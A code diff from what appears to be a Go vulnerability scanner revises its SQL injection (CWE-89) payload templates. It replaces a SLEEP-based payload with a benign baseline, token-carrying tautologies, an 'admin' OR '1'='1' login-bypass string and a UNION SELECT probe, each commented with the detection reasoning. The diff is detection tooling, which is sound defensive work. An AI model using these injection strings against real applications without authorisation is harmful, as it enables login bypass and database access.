@@ -38,9 +38,19 @@ func PayloadTemplates(cwe string) []Payload {
 	switch cwe {
 	case "CWE-89":
 		return []Payload{
-			{ID: "cwe89-or-1", Value: "' OR 1=1 -- " + tokenMarker, Notes: []string{"classic tautology; expect response diff or error-stack change"}, Expect: "response-diff"},
-			{ID: "cwe89-sleep", Value: "' AND SLEEP(2) -- " + tokenMarker, Notes: []string{"time-based; only auxiliary evidence in M0"}, Expect: "time", TimeoutMS: 6000},
-			{ID: "cwe89-union", Value: "' UNION SELECT NULL,NULL,NULL -- " + tokenMarker, Notes: []string{"column-count probing"}, Expect: "response-diff"},
+			// cwe89-benign is FIRST because payloads[0] doubles as the
+			// baseline: a normal lookup the app performs regardless (e.g.
+			// SELECT ... WHERE username='joychou'). The app's own login flow
+			// yields one baseline response (or a deliberate empty/error one).
+			{ID: "cwe89-benign", Value: "joychou", Notes: []string{"benign baseline; app runs its normal query path"}, Expect: "response-diff"},
+			// Variants keep the tautology/comment/union shapes but always
+			// embed the token inside a string literal so the taint lands in
+			// the SQL text (Statement.concat apps) or in a setString()/setObject()
+			// parameter (PreparedStatement apps). 'vt<token>' survives any
+			// quoting: '' OR 'vt..'='vt..'' is one valid literal expression.
+			{ID: "cwe89-or-token", Value: "' OR 'vt" + tokenMarker + "'='vt" + tokenMarker, Notes: []string{"tautology carrying the token inside a literal; self-comparison is TRUE and the token appears in the DB error/echo when reflected"}, Expect: "response-diff"},
+			{ID: "cwe89-comment", Value: "admin' OR '1'='1' # " + tokenMarker, Notes: []string{"comment-terminated variant"}, Expect: "response-diff"},
+			{ID: "cwe89-union", Value: "' UNION SELECT 'vt" + tokenMarker + "',NULL,NULL #", Notes: []string{"union probing; token text appears in result set when columns align"}, Expect: "response-diff"},
 		}
 	case "CWE-78":
 		return []Payload{
